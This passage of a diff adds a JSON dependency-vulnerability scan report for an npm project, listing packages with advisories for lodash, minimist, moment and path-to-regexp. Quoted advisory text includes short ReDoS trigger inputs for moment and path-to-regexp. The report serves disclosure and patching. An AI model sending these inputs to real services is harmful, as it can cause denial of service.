+                    "description": "Command Injection in lodash\n`lodash` versions prior to 4.17.21 are vulnerable to Command Injection via the template function.",
+                    "epss": 0.00741,
+                    "id": "CVE-2021-23337",
+                    "namespace": "npm",
+                    "percentile": 0.72143,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2021/05/GHSA-35jh-r3h4-6jhm/GHSA-35jh-r3h4-6jhm.json"
+                    ],
+                    "version_constraint": ">=0 <4.17.21",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "4.17.21"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "4.17.21",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "4.17.21"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:H/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-77",
+                        "CWE-94"
+                    ],
+                    "cve_finding": "F422",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:lodash:4.17.15:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Prototype Pollution in lodash\nVersions of lodash prior to 4.17.19 are vulnerable to Prototype Pollution. The functions `pick`, `set`, `setWith`, `update`, `updateWith`, and `zipObjectDeep` allow a malicious user to modify the prototype of Object if the property identifiers are user-supplied. Being affected by this issue requires manipulating objects based on user-provided property values or arrays.\n\nThis vulnerability causes the addition or modification of an existing property that will exist on all objects and may lead to Denial of Service or Code Execution under specific circumstances.",
+                    "epss": 0.02439,
+                    "id": "CVE-2020-8203",
+                    "namespace": "npm",
+                    "percentile": 0.84631,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2020/07/GHSA-p6mc-m468-83gw/GHSA-p6mc-m468-83gw.json"
+                    ],
+                    "version_constraint": ">=3.7.0 <4.17.19",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "4.17.19"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "4.17.19",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "4.17.21"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:H/AT:N/PR:N/UI:N/VC:N/VI:H/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1321",
+                        "CWE-770"
+                    ],
+                    "cve_finding": "F390",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "dfd4ce4b3074b9db8f663c2d65f95c2fe821eed461422f2008668f10c1a9b96f",
+            "name": "media-typer",
+            "version": "0.3.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 314,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "38615a9b469fb6fb"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/media-typer@0.3.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.1.0",
+                "latest_version_created_at": "2019-04-25T03:16:05.379Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/media-typer/-/media-typer-0.3.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "76afaa7a543d6a41e970e97f8145514f15483a4009d70477400bdbe11b158d2f285681630c64dcebbf702589949a49d41791f030b3a06f93be6b72b17d66a93d"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "be3d2fb487f17ade0611fea89dce3c1b8e7d9ba8ca6c99d40c6993d9ea8ed47e",
+            "name": "merge-descriptors",
+            "version": "1.0.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 323,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "daf717f667a3e5e3"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/merge-descriptors@1.0.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.0",
+                "latest_version_created_at": "2023-11-16T18:49:20.714Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/merge-descriptors/-/merge-descriptors-1.0.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "7028ba837fd9af58aa422eb249bb1e3355efa286bdf0dd30df58f3518ad73d7db1a8e6e61461c9d2d439bbbe07de6561ef02e8b93b1e672608ab7f60f1c369d7"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "21c6333924b3b70d94b6cbd55887f04f2ab28cc267f8802e858ebee2b354433d",
+            "name": "methods",
+            "version": "1.1.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 329,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "05172ff66245a939"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/methods@1.1.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.1.2",
+                "latest_version_created_at": "2016-01-18T02:53:56.364Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/methods/-/methods-1.1.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "89c9401de36a366ebccc5b676747bed4bdb250876fccda1ab8a53858103756f1ffbcf162785eea7d197051953e0c0f4ff5b3d7212f74ba5c68528087db7b15db"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "c7dc9d74496491f7dd1f9168d57bc06d40f525b5c7cdd021a253fd8831fdd84f",
+            "name": "mime",
+            "version": "1.4.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 338,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "3c01b46e335c11fd"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/mime@1.4.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "4.1.0",
+                "latest_version_created_at": "2025-09-12T17:53:01.376Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/mime/-/mime-1.4.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "288d7ea8e66ee43716eb06b26074b347fb572820c2e4e9b8b35cf64098c350bccb7267f70efcd2ee896e6381c24eb73ef4588a99652078d2e0ed6dee210bf1b5"
+                    }
+                },
+                "authors": "Robert Kieffer <robert@broofa.com>"
+            },
+            "safe_versions": [
+                "1.4.1",
+                "2.0.3"
+            ],
+            "advisories": []
+        },
+        {
+            "id": "5c149af980266c6080aa10bb11865ded6389c676fbd89986af5d1265ff84c84d",
+            "name": "mime-db",
+            "version": "1.52.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 347,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "bc15b35e35fd55f9"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/mime-db@1.52.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.54.0",
+                "latest_version_created_at": "2025-03-18T15:06:44.354Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/mime-db/-/mime-db-1.52.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "b0f538b95edd625bed589c70c311c3d0fba285536213b4f201b439496c43081f66518bce82ba103b061040e28f27c0886c4fb51135653a82b5502da7537818be"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "6f89655816a7741750c48df2caa3223545e75312373229e5254fe7dc049bf894",
+            "name": "mime-types",
+            "version": "2.1.35",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 356,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "c59da0c9b5d14962"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/mime-types@2.1.35",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "3.0.1",
+                "latest_version_created_at": "2025-03-26T22:53:47.851Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/mime-types/-/mime-types-2.1.35.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "64363e6cf9b9cd34c5f98a42ac053d9cad148080983d3d10b53d4d65616fe2cfbe4cd91c815693d20ebee11dae238323423cf2b07075cf1b962f9d21cda7978b"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "1c11f5d893d77b6d02690ff3f52d95733270da82e4ebe9bda10b0627d08763c7",
+            "name": "minimist",
+            "version": "1.2.5",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 368,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "3be0b98082e4c2d2"
+                },
+                {
+                    "path": "package.json",
+                    "line": 10,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "a14d9d207d7cf82b"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/minimist@1.2.5",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.8",
+                "latest_version_created_at": "2023-02-09T20:59:49.233Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/minimist/-/minimist-1.2.5.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "14cf6735462b4410042d9413df179943b7e630e060ea758d989293720b0979a2ecb4ffd43835691acaf93a15e185783a7feaad27cba267e3d4c640d67202172f"
+                    }
+                },
+                "authors": "James Halliday <mail@substack.net>"
+            },
+            "safe_versions": [
+                "0.2.4",
+                "1.2.6"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:minimist:1.2.5:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Prototype Pollution in minimist\nMinimist prior to 1.2.6 and 0.2.4 is vulnerable to Prototype Pollution via file `index.js`, function `setKey()` (lines 69-95).",
+                    "epss": 0.00882,
+                    "id": "CVE-2021-44906",
+                    "namespace": "npm",
+                    "percentile": 0.74651,
+                    "severity": "High",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2022/03/GHSA-xvch-5gv4-984h/GHSA-xvch-5gv4-984h.json"
+                    ],
+                    "version_constraint": ">=1.0.0 <1.2.6 || >=0 <0.2.4",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.2.6",
+                        "0.2.4"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "1.2.6",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "1.2.6"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1321"
+                    ],
+                    "cve_finding": "F390",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "17e7559cb9d7104b62e0a104a2dc2aadbfc417b49be6ee7bd894973a1bd8ad6e",
+            "name": "moment",
+            "version": "2.29.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 374,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "ab858eb350793f5d"
+                },
+                {
+                    "path": "package.json",
+                    "line": 11,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "3302404c17fd55c9"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/moment@2.29.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.30.1",
+                "latest_version_created_at": "2023-12-27T10:38:43.272Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/moment/-/moment-2.29.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "9079a8c9b70f57c4aacb9f43c0d0d8dc979fafae252bf6f2fdd6b456215cb80e031f4bd083943a65ee558a6c647d03520be325b3f2b1e77b3b4e33f54611440d"
+                    }
+                },
+                "authors": "Iskren Ivov Chernev <iskren.chernev@gmail.com>"
+            },
+            "safe_versions": [
+                "2.29.4"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:moment:2.29.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Moment.js vulnerable to Inefficient Regular Expression Complexity\n### Impact\n\n* using string-to-date parsing in moment (more specifically rfc2822 parsing, which is tried by default) has quadratic (N^2) complexity on specific inputs\n* noticeable slowdown is observed with inputs above 10k characters\n* users who pass user-provided strings without sanity length checks to moment constructor are vulnerable to (Re)DoS attacks\n\n### Patches\nThe problem is patched in 2.29.4, the patch can be applied to all affected versions with minimal tweaking.\n\n### Workarounds\nIn general, given the proliferation of ReDoS attacks, it makes sense to limit the length of the user input to something sane, like 200 characters or less. I haven't seen legitimate cases of date-time strings longer than that, so all moment users who do pass a user-originating string to constructor are encouraged to apply such a rudimentary filter, that would help with this but also most future ReDoS vulnerabilities.\n\n### References\nThere is an excellent writeup of the issue here: https://github.com/moment/moment/pull/6015#issuecomment-1152961973=\n\n### Details\nThe issue is rooted in the code that removes legacy comments (stuff inside parenthesis) from strings during rfc2822 parsing. `moment(\"(\".repeat(500000))` will take a few minutes to process, which is unacceptable.",
+                    "epss": 0.04179,
+                    "id": "CVE-2022-31129",
+                    "namespace": "npm",
+                    "percentile": 0.88186,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2022/07/GHSA-wc69-rhjr-hc9g/GHSA-wc69-rhjr-hc9g.json"
+                    ],
+                    "version_constraint": ">=2.18.0 <2.29.4",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "2.29.4"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "2.29.4",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "2.29.4"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1333",
+                        "CWE-400"
+                    ],
+                    "cve_finding": "F211",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:moment:2.29.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Path Traversal: 'dir/../../filename' in moment.locale\n### Impact\nThis vulnerability impacts npm (server) users of moment.js, especially if user provided locale string, eg `fr` is directly used to switch moment locale.\n\n### Patches\nThis problem is patched in 2.29.2, and the patch can be applied to all affected versions (from 1.0.1 up until 2.29.1, inclusive).\n\n### Workarounds\nSanitize user-provided locale name before passing it to moment.js.\n\n### References\n_Are there any links users can visit to find out more?_\n\n### For more information\nIf you have any questions or comments about this advisory:\n* Open an issue in [moment repo](https://github.com/moment/moment)\n",
+                    "epss": 0.00829,
+                    "id": "CVE-2022-24785",
+                    "namespace": "npm",
+                    "percentile": 0.73774,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2022/04/GHSA-8hfj-j24r-96c4/GHSA-8hfj-j24r-96c4.json"
+                    ],
+                    "version_constraint": ">=0 <2.29.2",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "2.29.2"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "2.29.2",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "2.29.4"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:H/VA:N/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-22",
+                        "CWE-27"
+                    ],
+                    "cve_finding": "F063",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "759ff5a1b604cba3a5a9b7d5145762ac11469950b7fde8064db50938cabf3911",
+            "name": "ms",
+            "version": "2.0.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 383,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "63481cfea9c9fc85"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/ms@2.0.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.1.3",
+                "latest_version_created_at": "2020-12-08T13:54:35.223Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/ms/-/ms-2.0.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "4e9a7ad0fe885090d3b8eabfe59f1c76c93326e8dfc2a7ce4e4af02308fb211212a679099d3e92c89e0f08f9c63281630bd75d85a979295218b40b7dee2c74e4"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [
+                "2.0.0"
+            ],
+            "advisories": []
+        },
+        {
+            "id": "1d4e775fd24115b1ee592c59fd03d14c8dace7924e8c947d1589144fe8905a46",
+            "name": "negotiator",
+            "version": "0.6.3",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 389,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "ee63b319ab6d4259"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/negotiator@0.6.3",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.0.0",
+                "latest_version_created_at": "2024-08-31T15:42:18.280Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/negotiator/-/negotiator-0.6.3.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "f8452ca863cbb0cfa3ff37428598ec9d7e758385eb1c53885f07e70953c695093f9398226a470ab2ec4239b051bba0d29bda29c3f3bab2559b25d82140ce1b06"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [
+                "0.6.1"
+            ],
+            "advisories": []
+        },
+        {
+            "id": "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99",
+            "name": "on-finished",
+            "version": "2.3.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 398,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "08fbf01aa466b030"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/on-finished@2.3.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.4.1",
+                "latest_version_created_at": "2022-02-22T16:10:48.714Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/on-finished/-/on-finished-2.3.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "8a4a9d906000c9ffd7fe03e15c6bdf800cad0d9b436ebf9b90d509d0df61e4c23f7667600acde5ea1a07adc52fe35b1129ec378c8c2ba78a900d788af7d52dc3"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "e95bd4f64cdf1091badd027c10ee7ef9fec8663f5e559cb40baa3c85565c846e",
+            "name": "parseurl",
+            "version": "1.3.3",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 410,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "94b5f1960a3ee07a"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/parseurl@1.3.3",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.3.3",
+                "latest_version_created_at": "2019-04-16T04:16:26.547Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/parseurl/-/parseurl-1.3.3.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "0a2c9e3b1153fc96723799b4cfd3df5f0e1208127a4b2833d43a65d30aa39610c418604fd469ec51510bd29eb78681b57dc8f77c7ca75e2f4d60ee2758e2fea9"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "643293e1b7f7b482ca538bdccb5476369efdbb30eed42461f5af49913ee27a58",
+            "name": "path-to-regexp",
+            "version": "0.1.7",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 419,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "bcb83f62f89f8e73"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/path-to-regexp@0.1.7",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "8.3.0",
+                "latest_version_created_at": "2025-09-02T21:13:13.739Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/path-to-regexp/-/path-to-regexp-0.1.7.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "e43164ba8aa5bf5b9840ac72f2898505e24f41c768134ecabf6b1f7ab0c2ac0ab5a21394f8c483b300c86e7c7760033ad2a20e9d86b9df00615d6d046cca27ad"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [
+                "0.1.12",
+                "1.9.0",
+                "3.3.0",
+                "6.3.0",
+                "8.0.0"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:path-to-regexp:0.1.7:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "path-to-regexp contains a ReDoS\n### Impact\n\nThe regular expression that is vulnerable to backtracking can be generated in versions before 0.1.12 of `path-to-regexp`, originally reported in CVE-2024-45296\n\n### Patches\n\nUpgrade to 0.1.12.\n\n### Workarounds\n\nAvoid using two parameters within a single path segment, when the separator is not `.` (e.g. no `/:a-:b`). Alternatively, you can define the regex used for both parameters and ensure they do not overlap to allow backtracking.\n\n### References\n\n- https://github.com/advisories/GHSA-9wv6-86v2-598j\n- https://blakeembrey.com/posts/2024-09-web-redos/",
+                    "epss": 0.00086,
+                    "id": "CVE-2024-52798",
+                    "namespace": "npm",
+                    "percentile": 0.25778,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/12/GHSA-rhx6-c78j-4q9w/GHSA-rhx6-c78j-4q9w.json"
+                    ],
+                    "version_constraint": ">=0 <0.1.12",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "0.1.12"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.1.12",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.1.12"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1333"
+                    ],
+                    "cve_finding": "F211",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:path-to-regexp:0.1.7:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "path-to-regexp outputs backtracking regular expressions\n### Impact\n\nA bad regular expression is generated any time you have two parameters within a single segment, separated by something that is not a period (`.`). For example, `/:a-:b`.\n\n### Patches\n\nFor users of 0.1, upgrade to `0.1.10`. All other users should upgrade to `8.0.0`.\n\nThese versions add backtrack protection when a custom regex pattern is not provided:\n\n- [0.1.10](https://github.com/pillarjs/path-to-regexp/releases/tag/v0.1.10)\n- [1.9.0](https://github.com/pillarjs/path-to-regexp/releases/tag/v1.9.0)\n- [3.3.0](https://github.com/pillarjs/path-to-regexp/releases/tag/v3.3.0)\n- [6.3.0](https://github.com/pillarjs/path-to-regexp/releases/tag/v6.3.0)\n\nThey do not protect against vulnerable user supplied capture groups. Protecting against explicit user patterns is out of scope for old versions and not considered a vulnerability.\n\nVersion [7.1.0](https://github.com/pillarjs/path-to-regexp/releases/tag/v7.1.0) can enable `strict: true` and get an error when the regular expression might be bad.\n\nVersion [8.0.0](https://github.com/pillarjs/path-to-regexp/releases/tag/v8.0.0) removes the features that can cause a ReDoS.\n\n### Workarounds\n\nAll versions can be patched by providing a custom regular expression for parameters after the first in a single segment. As long as the custom regular expression does not match the text before the parameter, you will be safe. For example, change `/:a-:b` to `/:a-:b([^-/]+)`.\n\nIf paths cannot be rewritten and versions cannot be upgraded, another alternative is to limit the URL length. For example, halving the attack string improves performance by 4x faster.\n\n### Details\n\nUsing `/:a-:b` will produce the regular expression `/^\\/([^\\/]+?)-([^\\/]+?)\\/?$/`. This can be exploited by a path such as `/a${'-a'.repeat(8_000)}/a`. [OWASP](https://owasp.org/www-community/attacks/Regular_expression_Denial_of_Service_-_ReDoS) has a good example of why this occurs, but the TL;DR is the `/a` at the end ensures this route would never match but due to naive backtracking it will still attempt every combination of the `:a-:b` on the repeated 8,000 `-a`.\n\nBecause JavaScript is single threaded and regex matching runs on the main thread, poor performance will block the event loop and can lead to a DoS. In local benchmarks, exploiting the unsafe regex will result in performance that is over 1000x worse than the safe regex. In a more realistic environment using Express v4 and 10 concurrent connections, this translated to average latency of ~600ms vs 1ms.\n\n### References\n\n* [OWASP](https://owasp.org/www-community/attacks/Regular_expression_Denial_of_Service_-_ReDoS)\n* [Detailed blog post](https://blakeembrey.com/posts/2024-09-web-redos/)",
+                    "epss": 0.00064,
+                    "id": "CVE-2024-45296",
+                    "namespace": "npm",
+                    "percentile": 0.20194,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/09/GHSA-9wv6-86v2-598j/GHSA-9wv6-86v2-598j.json"
+                    ],
+                    "version_constraint": ">=0.2.0 <1.9.0 || >=0 <0.1.10 || >=7.0.0 <8.0.0 || >=2.0.0 <3.3.0 || >=4.0.0 <6.3.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.9.0",
+                        "0.1.10",
+                        "8.0.0",
+                        "3.3.0",
+                        "6.3.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.1.10",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.1.12"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1333"
+                    ],
+                    "cve_finding": "F211",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "b60763bef2800c9ce265df6ebdcf10d8d561367fa8a761268ecad0e44904dcce",
+            "name": "proxy-addr",
+            "version": "2.0.7",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 425,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "08fb60fc1551a328"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/proxy-addr@2.0.7",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.7",
+                "latest_version_created_at": "2021-06-01T00:57:28.507Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/proxy-addr/-/proxy-addr-2.0.7.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
